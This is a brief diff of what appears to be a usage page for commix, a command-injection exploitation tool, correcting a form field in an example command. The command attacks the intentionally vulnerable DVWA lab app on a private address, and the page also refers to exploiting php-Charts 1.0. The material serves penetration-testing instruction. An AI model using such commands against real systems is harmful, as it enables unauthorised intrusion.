@@ -1,6 +1,6 @@
 #### 1. Exploiting [Damn Vulnerable Web App](http://www.dvwa.co.uk/):
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" --data="ip=127.0.0.1&submit=submit" --cookie="security=medium; PHPSESSID=nq30op434117mo7o2oe5bl7is4"`
+`root@kali:~/commix# python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" --data="ip=127.0.0.1&Submit=submit" --cookie="security=medium; PHPSESSID=nq30op434117mo7o2oe5bl7is4"`
     
 #### 2. Exploiting [php-Charts 1.0](http://www.exploit-db.com/exploits/25496/) using injection payload suffix & prefix string:
 
